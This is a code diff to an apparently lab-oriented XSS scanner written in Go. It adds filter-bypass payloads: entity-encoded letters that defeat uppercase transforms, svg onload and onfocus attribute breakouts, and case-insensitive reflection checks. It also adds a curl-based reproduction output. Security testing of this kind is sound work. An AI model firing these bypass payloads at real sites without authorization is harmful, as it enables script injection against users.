@@ -436,7 +436,7 @@ func probe(c *httpx.Client, in Input, token string, ep endpoint, u *ui.UI) ([]mo
 	entry.Status = resp.Status
 	entry.ContentType = resp.Header.Get("Content-Type")
 	entry.CSP = resp.Header.Get("Content-Security-Policy")
-	if !strings.Contains(string(resp.Body), token) {
+	if indexFold(string(resp.Body), token) < 0 {
 		entry.Context, entry.Encoding = "none", "none"
 		entry.Proof = "canary not reflected"
 		return nil, []model.SurfaceEntry{entry}, probes
@@ -474,7 +474,7 @@ func probe(c *httpx.Client, in Input, token string, ep endpoint, u *ui.UI) ([]mo
 		entry.Proof = "inert proof survived verbatim (quotes, >, <b>)"
 	} else {
 		ctx = "unknown"
-		if j := strings.Index(body, token); j >= 0 {
+		if j := indexFold(body, token); j >= 0 {
 			ctx = classify(resp.Body, j)
 		}
 		entry.Context = ctx
@@ -739,12 +739,19 @@ type candidate struct {
 	raw   bool
 	label string
 	enc   bool
+	fold  bool // match case-insensitively (payload defeated an uppercase transform)
 }
 
 func plainCand(s string) candidate  { return candidate{value: s, label: s} }
 func entityCand(s string) candidate { return candidate{value: s, label: s, enc: true} }
 func rawCand(human string) candidate {
 	return candidate{value: doublePercent(human), raw: true, label: human}
+}
+
+// upperCand marks a payload whose letters are numeric entities, so an
+// uppercase-transform filter cannot change it (lab 100).
+func upperCand(human string) candidate {
+	return candidate{value: human, label: human, fold: true}
 }
 
 // doublePercent encodes a value twice (labs that URL-decode input twice need
@@ -797,8 +804,11 @@ func bypassCandidates(kind, token string) []candidate {
 			entityCand(`&lt;img src=x onerror=` + call + `&gt;`),
 			entityCand(`&#60;svg onload=` + call + `&#62;`),
 			rawCand(`<svg onload=` + call + `>`),
+			upperCand(`<img src=x onerror=` + entityLetters(`alert('`+token+`')`) + `>`),
+			plainCand(`<svg onload=alert&#40;'` + token + `'&#41;>`),
 			plainCand(`<sCript>` + call + `</sCript>`),
 			plainCand(`<svg onload=` + call + `//`),
+			plainCand(`<svg/onload=` + call + `>`),
 		}
 	case "attribute":
 		return []candidate{
@@ -832,7 +842,7 @@ func dedupeCandidates(in []candidate) []candidate {
 	seen := map[string]bool{}
 	out := in[:0]
 	for _, c := range in {
-		key := fmt.Sprintf("%s|%s|%t|%t", c.value, c.label, c.raw, c.enc)
+		key := fmt.Sprintf("%s|%s|%t|%t|%t", c.value, c.label, c.raw, c.enc, c.fold)
 		if seen[key] {
 			continue
 		}
@@ -860,10 +870,14 @@ func contextPayloads(kind, token, level string) []candidate {
 			p = append(p,
 				plainCand(`<sCript>`+call+`</sCript>`),
 				plainCand(`<svg onload=`+call+`//`),
+				plainCand(`<svg/onload=`+call+`>`),
 				entityCand(`&lt;img src=x onerror=`+call+`&gt;`),
 				entityCand(`&#60;svg onload=`+call+`&#62;`),
+				plainCand(`<svg onload=alert&#40;'`+token+`'&#41;>`),
+				upperCand(`<img src=x onerror=`+entityLetters(`alert('`+token+`')`)+`>`),
 				rawCand(`<svg onload=`+call+`>`),
 				plainCand(`<body onscroll=`+call+`><br><input autofocus>`),
+				plainCand(`"><svg onload=`+call+`>"@x.y`),
 			)
 		}
 		return p
@@ -879,6 +893,7 @@ func contextPayloads(kind, token, level string) []candidate {
 				plainCand(`'><img src=x onerror=`+call+`>`),
 				plainCand(`" onmouseover=`+call+` "`),
 				entityCand(`&quot;><svg onload=`+call+`>`),
+				plainCand(`" autofocus onfocus=alert&#40;'`+token+`'&#41; x="`),
 			)
 		}
 		return p
@@ -967,8 +982,14 @@ func candidateURL(ep endpoint, cand candidate) string {
 }
 
 // survives reports whether the payload reached the browser in an executable
-// form, accounting for servers that HTML- or URL-decode the input.
+// form. An entity-encoded delimiter (`&lt;img…`) is only executable when the
+// server decoded it into real markup — a raw `&lt;` in a text node renders as
+// text. Entity-encoded characters *inside* a real tag (labs 17/100) are plain
+// candidates: the browser decodes attribute values, so raw reflection suffices.
 func survives(body string, cand candidate) bool {
+	if cand.fold {
+		return strings.Contains(strings.ToLower(body), strings.ToLower(cand.label))
+	}
 	if cand.enc {
 		return strings.Contains(body, html.UnescapeString(cand.label))
 	}
@@ -981,6 +1002,20 @@ func survives(body string, cand candidate) bool {
 		}
 	}
 	return false
+}
+
+// entityLetters renders every ASCII letter as a numeric character reference so
+// a filter that uppercases input cannot change the payload (lab 100).
+func entityLetters(s string) string {
+	var b strings.Builder
+	for _, r := range s {
+		if (r >= 'a' && r <= 'z') || (r >= 'A' && r <= 'Z') {
+			fmt.Fprintf(&b, "&#%d;", r)
+		} else {
+			b.WriteRune(r)
+		}
+	}
+	return b.String()
 }
 
 // breakoutProof closes a comment/RCDATA element with an inert tag and reports
@@ -1058,8 +1093,8 @@ func payloadFinding(base, reqURL, ua, param, kind, payload string, resp *httpx.R
 		Target:   base,
 		URL:      reqURL,
 		Evidence: fmt.Sprintf("Request: GET %s\nResponse: HTTP %d · %s\nContext: %s\nPayload: %s\nCSP: %s\n\n...%s...",
-			reqURL, resp.Status, resp.Header.Get("Content-Type"), kind, payload, cspOrNone(resp), windowAround(resp.Body, token, 160)),
-		Repro: fmt.Sprintf("curl -sS -A '%s' '%s' | grep -F '%s'", ua, reqURL, token),
+			reqURL, resp.Status, resp.Header.Get("Content-Type"), kind, payload, cspOrNone(resp), payloadWindow(resp.Body, payload, token)),
+		Repro: fmt.Sprintf("curl -sS -A '%s' '%s' | grep -iF '%s'", ua, reqURL, grepFrag(payload, token)),
 		Description: "A context-specific payload survived server-side filtering and was reflected verbatim. " +
 			"Server-side reflection is confirmed; browser execution was not verified by ARAH — verify manually or with a " +
 			"headless browser. Payload: `" + payload + "`.",
@@ -1067,7 +1102,67 @@ func payloadFinding(base, reqURL, ua, param, kind, payload string, resp *httpx.R
 	}
 }
 
+// payloadWindow finds evidence even when the payload was case-transformed or
+// its letters were numeric entities (the raw token no longer appears).
+func payloadWindow(body []byte, payload, token string) string {
+	if w := windowAround(body, payload, 160); w != "" {
+		return w
+	}
+	if w := windowAroundFold(body, payload, 160); w != "" {
+		return w
+	}
+	if w := windowAround(body, token, 160); w != "" {
+		return w
+	}
+	return windowAroundFold(body, grepFrag(payload, token), 160)
+}
+
+// grepFrag returns a quote-free, case-stable fragment for the repro pipe.
+func grepFrag(payload, token string) string {
+	frag := payload
+	if i := strings.IndexAny(frag, `'"`); i >= 0 {
+		frag = frag[:i]
+	}
+	frag = strings.TrimSpace(frag)
+	if len(frag) > 32 {
+		frag = frag[:32]
+	}
+	if frag == "" {
+		return token
+	}
+	return frag
+}
+
+func windowAroundFold(body []byte, needle string, n int) string {
+	s := string(body)
+	i := strings.Index(strings.ToLower(s), strings.ToLower(needle))
+	if i < 0 {
+		return ""
+	}
+	start := i - n
+	if start < 0 {
+		start = 0
+	}
+	end := i + len(needle) + n
+	if end > len(s) {
+		end = len(s)
+	}
+	return strings.TrimSpace(s[start:end])
+}
+
 // ---- helpers ----
+
+// indexFold returns the index of needle in s, falling back to an ASCII
+// case-insensitive search (an uppercase-transform filter rewrites the canary).
+func indexFold(s, needle string) int {
+	if i := strings.Index(s, needle); i >= 0 {
+		return i
+	}
+	if needle == "" {
+		return -1
+	}
+	return strings.Index(strings.ToLower(s), strings.ToLower(needle))
+}
 
 func newToken() string {
 	var b [4]byte
